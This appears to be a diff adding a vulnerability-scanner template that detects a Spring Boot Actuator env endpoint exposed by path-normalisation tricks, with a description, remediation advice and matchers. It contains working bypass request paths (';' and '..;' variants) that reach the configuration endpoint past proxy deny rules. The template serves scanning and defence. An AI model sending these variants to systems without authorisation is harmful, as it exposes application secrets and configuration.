@@ -1,0 +1,68 @@
+id: springboot-env-acl-bypass
+
+info:
+  name: Spring Boot Actuator env - Path Normalisation Access Control Bypass
+  author: pdneo
+  severity: medium
+  description: |
+    The Spring Boot Actuator env endpoint is blocked on its plain path (/actuator/env), but is served through a path-parameter (;) or "..;" variant of that path. Front-end deny rules (nginx location blocks, load balancer or WAF path rules) match the raw path, while Tomcat and Spring MVC strip path parameters before routing, so the rule can be bypassed.
+    The variants are sent only after the plain path did not return the endpoint, so a finding is a real bypass rather than an open actuator.
+  impact: |
+    An unauthenticated attacker can read the application's resolved configuration (property sources, profiles, and on Spring Boot 2.x most property values) despite the deny rule, and usually the other actuator endpoints such as heapdump through the same variant.
+  remediation: |
+    Secure actuator endpoints inside the application with Spring Security (EndpointRequest matchers), expose only the endpoints you need with management.endpoints.web.exposure.include, or move them to a separate management.server.port that is not published. If a proxy rule is kept, match the normalised path or reject requests that contain ';'.
+  reference:
+    - https://docs.spring.io/spring-boot/reference/actuator/endpoints.html
+    - https://www.wiz.io/blog/spring-boot-actuator-misconfigurations
+    - https://hacktricks.wiki/en/network-services-pentesting/pentesting-web/spring-actuators.html
+  classification:
+    cpe: cpe:2.3:a:vmware:spring_boot:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 5
+    vendor: vmware
+    product: spring_boot
+  tags: misconfig,unauth,exposure,springboot,actuator,env,bypass,vmware,spring
+
+flow: http(1) && http(2)
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/actuator/env"
+
+    matchers:
+      - type: word
+        part: body
+        words:
+          - '"propertySources"'
+        negative: true
+        internal: true
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/actuator;/env"
+      - "{{BaseURL}}/actuator/env;"
+      - "{{BaseURL}}/x/..;/actuator/env"
+      - "{{BaseURL}}/;/actuator/env"
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: body
+        words:
+          - '"activeProfiles"'
+          - '"propertySources"'
+        condition: and
+
+      - type: word
+        part: header
+        words:
+          - "application/json"
+          - "application/vnd.spring-boot.actuator"
+        condition: or
+
+      - type: status
+        status:
+          - 200
